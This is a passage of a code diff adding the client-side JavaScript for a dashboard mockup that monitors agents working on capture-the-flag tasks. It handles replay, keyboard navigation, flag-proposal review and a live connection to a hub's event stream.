+      if (d !== 'live') stopPlay();
+    } else if (d === 'history') {
+      state.view = 'history';
+      state.historySeq = 9600;
+      state.sel = { kind: 'message', id: newestAt(9600).id };
+    }
+    render();
+  }
+  function stopPlay() { state.playing = false; if (timer) { clearInterval(timer); timer = null; } }
+  function startPlay() {
+    stopPlay();
+    state.playing = true;
+    timer = setInterval(function () {
+      var next = state.historySeq + Math.max(1, Math.round(7 * state.speed));
+      if (next >= SESSION.seq) { state.historySeq = SESSION.seq; stopPlay(); state.data = 'live'; state.view = 'live'; render(); return; }
+      state.historySeq = next;
+      render();
+    }, 120);
+  }
+  function setTheme(v) {
+    if (v === 'system') document.documentElement.removeAttribute('data-theme');
+    else document.documentElement.setAttribute('data-theme', v);
+    render();
+  }
+  function moveFeedFocus(dir) {
+    var rows = Array.prototype.slice.call(document.querySelectorAll('.row-btn'));
+    if (!rows.length) return;
+    var idx = rows.indexOf(document.activeElement);
+    if (idx === -1) idx = 0;
+    var next = Math.max(0, Math.min(rows.length - 1, idx + dir));
+    rows.forEach(function (r) { r.setAttribute('tabindex', '-1'); });
+    rows[next].setAttribute('tabindex', '0');
+    var li = rows[next].closest('.row');
+    var id = li ? li.getAttribute('data-id') : null;
+    if (id) {
+      select('message', id);
+      var again = document.querySelector('.row-btn[data-id="' + id + '"]');
+      if (again) { again.setAttribute('tabindex', '0'); again.focus(); }
+    } else rows[next].focus();
+  }
+  function moveTabFocus(dir) {
+    var tabs = Array.prototype.slice.call(document.querySelectorAll('.tab'));
+    var idx = tabs.findIndex(function (t) { return t.getAttribute('aria-selected') === 'true'; });
+    var next = (idx + dir + tabs.length) % tabs.length;
+    state.tab = tabs[next].getAttribute('data-tab');
+    state.inspOpen = window.matchMedia('(max-width: 1279px)').matches ? true : state.inspOpen;
+    render();
+    var t2 = document.querySelector('.tab[aria-selected="true"]');
+    if (t2) t2.focus();
+  }
+
+  document.addEventListener('click', function (ev) {
+    var t = ev.target.closest('[data-act]');
+    if (!t) return;
+    var act = t.getAttribute('data-act');
+    if (act === 'view') { setView(t.getAttribute('data-view')); }
+    else if (act === 'dev-view') { setView(t.getAttribute('data-v')); }
+    else if (act === 'dev-data') { setData(t.getAttribute('data-v')); }
+    else if (act === 'dev-theme') { setTheme(t.getAttribute('data-v')); }
+    else if (act === 'dev-hide') { state.devHidden = true; renderDevtools(); }
+    else if (act === 'theme') { /* handled on change */ }
+    else if (act === 'msg') { select('message', t.getAttribute('data-id')); }
+    else if (act === 'agent') { select('agent', t.getAttribute('data-id')); }
+    else if (act === 'task') { select('task', t.getAttribute('data-id')); }
+    else if (act === 'board-col') { state.view = 'board'; render(); }
+    else if (act === 'tab') { state.tab = t.getAttribute('data-tab'); state.inspOpen = true; render(); document.querySelector('.tab[aria-selected="true"]').focus(); }
+    else if (act === 'close-insp') { state.inspOpen = false; render(); }
+    else if (act === 'roster') { state.rosterOpen = !state.rosterOpen; render(); }
+    else if (act === 'scrim') { state.inspOpen = false; state.rosterOpen = false; render(); }
+    else if (act === 'nudge') { nudgeModal(); }
+    else if (act === 'close-modal') { closeModal(); }
+    else if (act === 'send-nudge') { closeModal(); toast('nudge queued (mockup: no session write)'); }
+    else if (act === 'scope') { toast('scope: ' + SESSION.statement); }
+    else if (act === 'toast') { toast(t.getAttribute('data-msg') || 'ok'); }
+    else if (act === 'raw') { state.raw = !state.raw; render(); }
+    else if (act === 'proposal') {
+      var pid = t.getAttribute('data-id');
+      var to = t.getAttribute('data-to');
+      var prop = PROPOSALS.filter(function (x) { return x.id === pid; })[0];
+      if (prop) {
+        prop.state = to;
+        if (to === 'confirmed') prop.verified = 'CTFd accepted';
+        if (to === 'rejected') prop.verified = 'rejected by host';
+        toast(to === 'confirmed' ? 'flag confirmed and submitted (host)' : to === 'needs-evidence' ? 'evidence requested from ' + prop.by : 'proposal rejected');
+        render();
+      }
+    }
+    else if (act === 'reveal') {
+      var id = t.getAttribute('data-id');
+      state.reveal[id] = !state.reveal[id];
+      toast(state.reveal[id] ? 'flag revealed — audit: evidence.revealed' : 'flag masked again');
+      render();
+    }
+    else if (act === 'pause') { toast('delivery paused for this agent (mockup)'); }
+    else if (act === 'live') { stopPlay(); setView('live'); }
+    else if (act === 'play') { if (state.playing) { stopPlay(); render(); } else { startPlay(); render(); } }
+    else if (act === 'retry') { toast('retrying… (mockup)'); }
+    else if (act === 'clear-filters') { state.filters = { origin: 'all', agent: 'all', type: 'all', q: '' }; render(); }
+    else if (act === 'generate') {
+      var m = document.getElementById('manifest');
+      if (m) m.textContent = 'manifest sha256 4f1c9a2e… · bytes 48 223 · through seq ' + fmtNum(SESSION.seq) + ' · redaction default · regenerating produces the same hash';
+      toast('report generated (mockup)');
+    }
+  });
+
+  document.addEventListener('change', function (ev) {
+    var t = ev.target.closest('[data-act]');
+    if (!t) return;
+    var act = t.getAttribute('data-act');
+    if (act === 'theme') { setTheme(t.value); }
+    else if (act === 'filter') {
+      state.filters[t.getAttribute('data-filter')] = t.value;
+      render();
+      var f = document.querySelector('[data-filter="' + t.getAttribute('data-filter') + '"]');
+      if (f) f.focus();
+    } else if (act === 'speed') { state.speed = Number(t.value); }
+    else if (act === 'scrub') { state.historySeq = Number(t.value); stopPlay(); state.sel = { kind: 'message', id: newestAt(state.historySeq).id }; render(); }
+    else if (act === 'jump') { var v = Number(t.value); if (v >= 1 && v <= SESSION.seq) { state.historySeq = v; stopPlay(); state.sel = { kind: 'message', id: newestAt(v).id }; render(); } }
+  });
+
+  document.addEventListener('input', function (ev) {
+    var t = ev.target.closest('[data-act]');
+    if (!t) return;
+    if (t.getAttribute('data-act') === 'scrub') {
+      state.historySeq = Number(t.value);
+      var lab = document.querySelector('[data-c="replay-bar"] .rl b');
+      if (lab) lab.textContent = fmtNum(state.historySeq);
+    }
+    if (t.getAttribute('data-act') === 'search') {
+      state.filters.q = t.value;
+      var list = document.querySelector('[data-c="feed"]');
+      if (list) {
+        var wrap = list.parentNode;
+        var fresh = renderFeed(asOf(), false, false, false);
+        wrap.replaceWith(fresh);
+      }
+    }
+  });
+
+  document.addEventListener('keydown', function (ev) {
+    if (ev.key === 'Tab' && document.getElementById('modalRoot').children.length) { trapTab(ev); return; }
+    if (ev.key === 'Escape') {
+      if (document.getElementById('modalRoot').children.length) { closeModal(); return; }
+      if (state.inspOpen || state.rosterOpen) { state.inspOpen = false; state.rosterOpen = false; render(); return; }
+    }
+    var inFeed = ev.target.closest && ev.target.closest('.feed');
+    if (inFeed && (ev.key === 'ArrowDown' || ev.key === 'j')) { ev.preventDefault(); moveFeedFocus(1); return; }
+    if (inFeed && (ev.key === 'ArrowUp' || ev.key === 'k')) { ev.preventDefault(); moveFeedFocus(-1); return; }
+    var onTab = ev.target.closest && ev.target.closest('.tab');
+    if (onTab && (ev.key === 'ArrowRight' || ev.key === 'ArrowLeft')) { ev.preventDefault(); moveTabFocus(ev.key === 'ArrowRight' ? 1 : -1); return; }
+    if (ev.key === '?' && !ev.target.closest('input, textarea, select')) {
+      ev.preventDefault();
+      openModal('Keyboard', el('div', { class: 'kv' }, [
+        el('dt', { text: 'j / k' }), el('dd', { text: 'next / previous activity row' }),
+        el('dt', { text: 'Enter' }), el('dd', { text: 'open the focused row in the inspector' }),
+        el('dt', { text: '← / →' }), el('dd', { text: 'move between inspector tabs' }),
+        el('dt', { text: 'Esc' }), el('dd', { text: 'close dialog, then inspector' }),
+        el('dt', { text: '?' }), el('dd', { text: 'this dialog' })
+      ]), el('div', { class: 'mfoot' }, [el('button', { class: 'btn btn-sm', 'data-act': 'close-modal', text: 'Close' })]));
+    }
+  });
+
+  // Enter on a focused feed row opens it (buttons already fire click on Enter).
+  document.getElementById('scrim').addEventListener('click', function () {
+    state.inspOpen = false; state.rosterOpen = false; render();
+  });
+
+  /* boot ------------------------------------------------------------------ */
+  (function applyParams() {
+    var p = new URLSearchParams(location.search);
+    if (p.get('view')) state.view = p.get('view');
+    if (p.get('data')) state.data = p.get('data');
+    if (state.view === 'history') { state.data = 'history'; }
+    if (state.data === 'history') { state.view = 'history'; }
+    if (state.data === 'history' && p.get('seq')) state.historySeq = Number(p.get('seq'));
+    if (state.data === 'history' && !p.get('sel')) state.sel = { kind: 'message', id: newestAt(state.historySeq).id };
+    if (p.get('theme')) document.documentElement.setAttribute('data-theme', p.get('theme'));
+    if (p.get('dev') === '0') state.devHidden = true;
+    if (p.get('insp') === '1') state.inspOpen = true;
+    if (p.get('sel')) {
+      var parts = String(p.get('sel')).split(':');
+      if (parts.length === 2) {
+        state.sel = { kind: parts[0], id: parts[1] };
+        state.tab = p.get('tab') || (parts[0] === 'agent' ? 'agent' : parts[0] === 'task' ? 'task' : 'message');
+      }
+    }
+  })();
+
+  /* ── live bridge (mockup only): /design?live=1&token=… ──────────────────────
+     Replaces the synthetic session with the hub's board and event stream.
+     Not part of the design; the dev switcher is hidden in this mode. */
+  (function liveBridge() {
+    var p = new URLSearchParams(location.search);
+    if (p.get('live') !== '1') return;
+    var token = p.get('token') || '';
+    var hub = p.get('hub') || location.origin;
+    var seen = {};
+    var pending = false;
+    function api(path) { return hub + path + (path.indexOf('?') >= 0 ? '&' : '?') + 'token=' + encodeURIComponent(token); }
+    function z(n) { return (n < 10 ? '0' : '') + n; }
+    function hhmmss(ms) { var d = new Date(ms); return z(d.getHours()) + ':' + z(d.getMinutes()) + ':' + z(d.getSeconds()); }
+    function short(name) { return String(name).split('/')[0]; }
+    state.devHidden = true;
+    state.data = 'empty';
+    state.sel = { kind: 'message', id: null };
+    EVENTS.length = 0; AGENTS.length = 0; TASKS.length = 0; ALERTS.length = 0; PROPOSALS.length = 0;
+    SESSION.seq = 0; SESSION.name = 'warroom · live';
+    document.getElementById('devtools').hidden = true;
+    function upsertAgent(name, seq) {
+      var a = AGENTS.filter(function (x) { return x.id === name; })[0];
+      if (a) { a.sinceSeq = seq; return a; }
+      a = agent({
+        id: name, name: short(name), owner: short(name), node: 'tailnet',
+        harness: String(name).split('/')[1] || 'cli', harnessVersion: 'unknown', model: 'unknown',
+        profile: 'ctf', status: 'working', since: 'now', sinceSeq: seq,
+        task: null, taskLabel: 'no task', inState: 'live',
+        caps: { tier: 'T1', wake: 'poll', status: false, usage: false, hooks: false, mcp: true, attach: false, idle: false },
+        capProv: { wake: 'declared', status: 'declared', usage: 'declared', hooks: 'declared', mcp: 'declared', attach: 'declared', idle: 'declared' },
+        spend: null, heartbeat: 'unknown', queue: 0,
+        instruction: { path: 'unknown', digest: 'unknown', template: 'unknown', ok: false },
+        statusHistory: []
+      });
+      AGENTS.push(a);
+      return a;
+    }
+    function upsertTask(t) {
+      var x = TASKS.filter(function (y) { return y.id === t.id; })[0];
+      if (x) { x.state = t.state; return x; }
+      x = { id: t.id, title: t.title, state: t.state, profile: 'ctf', points: null,
+            owner: null, age: '', stateSeq: 0, desc: '', ref: null, claims: [] };
+      TASKS.push(x);
+      return x;
+    }
+    function scheduleRender() {
+      if (pending) return;
+      pending = true;
+      setTimeout(function () {
+        pending = false;
+        var f = document.getElementById('feed');
+        var top = f ? f.scrollTop : 0;
+        render();
+        var nf = document.getElementById('feed');
+        if (nf) nf.scrollTop = top;
+      }, 250);
+    }
+    function upsertProposal(taskId, p, verified) {
+      var prop = {
+        id: 'P-' + taskId, task: taskId, answer: p.answer,
+        by: short(p.by), at: hhmmss(p.at_ms || Date.now()),
+        conf: p.confidence || 'not reported', confSrc: 'agent-reported',
+        sources: (p.sources || []).length, verified: verified || 'not verified',
+        state: p.state || 'pending', why: p.why || ''
+      };
+      var prev = PROPOSALS.filter(function (x) { return x.task === taskId; })[0];
+      if (prev) { PROPOSALS[PROPOSALS.indexOf(prev)] = prop; } else { PROPOSALS.push(prop); }
+    }
+    function ingest(ev) {
+      if (seen[ev.seq]) return;
+      seen[ev.seq] = true;
+      SESSION.seq = Math.max(SESSION.seq, ev.seq);
+      var d = ev.data || {};
+      var who = d.from || ev.actor;
+      var opts = { task: d.task_id || null };
+      if (d.provenance && d.provenance.taint) opts.taint = d.provenance.taint;
+      var text;
+      switch (ev.type) {
+        case 'message.sent': text = d.text; break;
+        case 'task.created': text = 'new task ' + d.task_id + ' · ' + d.title; break;
+        case 'task.claimed': text = who + ' claimed ' + d.task_id + ' via ' + (d.approach || 'default'); break;
+        case 'task.solved': text = who + ' proposed ' + d.task_id + ' solved' + (d.flag ? ' · flag attached' : ''); break;
+        case 'session.created': text = 'session started'; break;
+        default: text = ev.type;
+      }
+      var e = E(hhmmss(ev.ts_ms), 'msg', ev.actor === 'host' ? 'host' : 'peer', who, text, opts);
+      e.seq = ev.seq; e.id = 'ev_' + ev.seq;
+      EVENTS.push(e);
+      // Arrival is not order: replay is ascending, live is interleaved. Sort once.
+      EVENTS.sort(function (a, b) { return b.seq - a.seq; });
+      EVENTS.forEach(function (x, i) { x.index = i; });
+      if (ev.type === 'message.sent' || ev.type === 'task.claimed') {
+        var ag = upsertAgent(who, ev.seq);
+        ag.inState = hhmmss(ev.ts_ms);
+        ag.taskLabel = opts.task || 'chat';
+      }
+      if (ev.type === 'task.flag_proposed') upsertProposal(d.task_id, d, null);
+      if (ev.type === 'task.flag_reviewed') {
+        var pp = PROPOSALS.filter(function (x) { return x.task === d.task_id; })[0];
+        if (pp) {
+          pp.state = d.verdict;
+          pp.verified = d.verdict === 'confirmed' ? 'host confirmed' : d.verdict === 'rejected' ? 'rejected by host' : 'needs more evidence';
+        }
+      }
+      if (ev.type === 'task.created') upsertTask({ id: d.task_id, title: d.title, state: 'open' });
+      if (ev.type === 'task.claimed' || ev.type === 'task.solved') {
+        var t = TASKS.filter(function (y) { return y.id === d.task_id; })[0];
+        if (t) {
+          if (ev.type === 'task.claimed') { t.state = 'claimed'; t.owner = short(who); t.claims.push({ agent: short(who), approach: d.approach || 'default' }); }
+          else t.state = 'solved';
+        }
+      }
+      state.data = 'live';
+      if (!state.sel.id) state.sel = { kind: 'message', id: e.id };
+      scheduleRender();
+    }
+    fetch(hub + '/health').then(function (r) { return r.json(); }).then(function (h) {
+      SESSION.name = 'warroom · ' + String(h.session || '').slice(0, 10);
+      if (h.scope && h.scope.text) SESSION.statement = h.scope.text;
+      SESSION.tailnet = 'unknown'; SESSION.latency = 'unknown'; SESSION.p50 = 'unknown';
+      if (h.started_ms) SESSION.uptime = Math.max(0, Math.round((Date.now() - h.started_ms) / 60000)) + 'm';
+      scheduleRender();
+    }).catch(function () {});
+    fetch(api('/api/board')).then(function (r) { return r.json(); }).then(function (b) {
+      (b.agents || []).forEach(function (x) { upsertAgent(x.name, x.last_seq); });
+      (b.tasks || []).forEach(function (t) {
+        var x = upsertTask(t);
+        x.state = t.state;
+        x.claims = (t.claims || []).map(function (c) { return { agent: short(c.agent), approach: c.approach }; });
+        if (x.claims.length) x.owner = x.claims[0].agent;
+        if (t.proposed) upsertProposal(t.id, t.proposed, t.verified);
+      });
+      SESSION.seq = Math.max(SESSION.seq, b.seq || 0);
+      scheduleRender();
+    }).catch(function () {});
+    var es = new EventSource(api('/api/events'));
+    es.onmessage = function (m) { try { ingest(JSON.parse(m.data)); } catch (err) {} };
+  })();
+
+  initDevtools();
+  render();
+})();
+</script>
+</body>
+</html>
